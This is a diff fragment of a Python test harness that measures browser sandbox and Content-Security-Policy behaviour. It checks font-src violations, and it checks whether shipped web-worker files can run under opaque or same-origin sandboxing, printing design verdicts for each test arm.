+    # through the load result the arm's own doc disowns.
+    for base_sid, fix_sid in (("S1", "S11"), ("S2", "S12")):
+        fv = (len(blocked_by(base_sid, "font")), len(blocked_by(fix_sid, "font")))
+        ok = fv[0] == fv[1]
+        if not ok:
+            fails.append(f"{fix_sid} font-src violations moved")
+        print(
+            f"  {'✅' if ok else '❌'} {base_sid}/{fix_sid} font-src violations "
+            f"{fv[0]} → {fv[1]}  ← the arm's real verdict"
+        )
+
+    # ── ⛔⛔ the SHIPPED-WORKER arms — APP-25 / APP-28 ───────────────────────
+    #
+    # A QUESTION, not a check: both answers are implementable and they are
+    # different designs, so pinning either as "want" would turn a measurement
+    # into a preference. Only the control is a check.
+    print("\n=== VERDICT — can a release SHIP a worker as a file? (APP-25 / APP-28)")
+    w1 = r("W1", "worker")
+    print(f"  control (W1 blob: worker, the shape 9 apps ship today): {w1}")
+    if w1 != "allowed":
+        print(
+            "  ⛔ INCONCLUSIVE — the rig cannot start a worker at all, so every refusal "
+            "below is the rig. W2/W3/W4 say nothing."
+        )
+        return 2
+    fails_before = len(fails)
+    print(f"  ✅ control holds\n")
+    def detail(sid, probe):
+        for p in results.get(sid, {}).get("probes", []):
+            if p["probe"] == probe:
+                return p.get("detail", "")
+        return ""
+
+    for sid in ("W1", "W2", "W3", "W4"):
+        print(
+            f"  {sid}: location.origin={r(sid, 'origin')!r}  "
+            f"effective={'REAL' if r(sid, 'storage') == 'allowed' else 'OPAQUE'}  "
+            f"worker={r(sid, 'worker')!r}  {detail(sid, 'worker')}"
+        )
+    print(
+        "  ⚠ `location.origin` is NOT the opacity witness — W4 reports a real one while\n"
+        "    its effective origin is opaque. `effective` above is same-origin storage,\n"
+        "    which throws in an opaque origin and answers in a real one."
+    )
+    print(
+        "\n  ⇒ W3 allowed + W4 blocked ⇒ ⭐ THE DECIDING ANSWER IS 'allow-same-origin':\n"
+        "       a shipped worker needs the document's EFFECTIVE origin to be real, so\n"
+        "       §5.2's file set cannot be both opaque-sandboxed and run a worker. `worker`\n"
+        "       then costs a PER-RELEASE ORIGIN plus `allow-same-origin` — a deployment\n"
+        "       requirement (real DNS / a registered scheme), not a code change — and the\n"
+        "       isolation argument rests entirely on that origin being release-scoped.\n"
+        "     ⇒ W3 allowed + W4 allowed ⇒ the URL-origin is enough: a file set can be\n"
+        "       sandboxed AND serve workers, and both of §5.2's MUSTs hold at once.\n"
+        "     ⇒ W2 allowed ⇒ an opaque srcdoc document can start a worker from a foreign\n"
+        "       origin, which would make the whole file-set design optional for `worker`.\n"
+        "     ⚠ Whatever the engines say, OUR policy derivation is a second and separate\n"
+        "       limit: `WORKER_SRC_GRANTED` is `blob:` only, so `worker-src` cannot name a\n"
+        "       shipped worker's URL at all. These arms splice past it deliberately — the\n"
+        "       platform answer and our answer are different findings."
+    )
+    if len(fails) != fails_before:
+        pass
 
     if fails:
         print(f"\n  {len(fails)} check(s) failed: {', '.join(fails)}")
